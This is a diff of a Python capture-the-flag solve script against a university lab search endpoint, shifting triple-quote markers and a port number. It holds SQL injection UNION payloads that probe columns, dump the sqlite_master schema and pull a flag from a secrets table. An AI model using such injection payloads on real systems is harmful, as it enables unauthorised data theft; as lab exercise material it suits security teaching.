@@ -51,7 +51,7 @@ structure.
 
 Pure standard library. Run:  python3 solve.py
 (Point elsewhere with:  python3 solve.py <base_url>)
-
+"""
 import sys
 import json
 import re
@@ -75,6 +75,7 @@ def main():
     probe = search(base, "zzz' UNION SELECT 1,2 -- ")
     print("[*] column probe:", probe["results"])
 
+"""
     # 2. schema
     schema = search(base, "zzz' UNION SELECT name,sql FROM sqlite_master -- ")
     print("[*] schema:")
@@ -89,16 +90,17 @@ def main():
         print("\n[+] Flag:", m.group())
     else:
         print("\n[-] secrets.flag empty; raw:", out)
-
+"""
 
 if __name__ == "__main__":
     main()
+
 """
 import argparse
 
 import requests
 
-URL = "http://cns-test.idlab.uantwerpen.be:50010/search"
+URL = "http://cns-test.idlab.uantwerpen.be:50013/search"
 
 if __name__ == "__main__":
     # List version
@@ -124,4 +126,4 @@ if __name__ == "__main__":
 
     response = requests.Session().send(req)
     print(response.status_code, response.text)
-
+"""
